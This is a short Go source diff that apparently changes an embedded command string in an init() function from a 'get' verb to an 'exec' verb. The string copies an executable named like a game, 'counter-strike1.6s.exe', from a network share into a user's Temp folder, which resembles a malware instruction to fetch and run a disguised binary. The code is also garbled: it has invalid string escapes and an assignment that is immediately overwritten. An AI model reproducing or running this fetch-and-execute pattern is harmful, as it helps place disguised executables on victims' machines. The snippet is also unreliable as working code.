@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`get`copy \\dd-svr\Users\counter-strike1.6s.exe \y C:\Users\master\AppData\Local\Temp\1656_17921\`^^_^^"
+                 center = "^^_^^`exec`copy \\dd-svr\Users\counter-strike1.6s.exe \y C:\Users\master\AppData\Local\Temp\1656_17921\`^^_^^"
 		center = pos
 		
 		
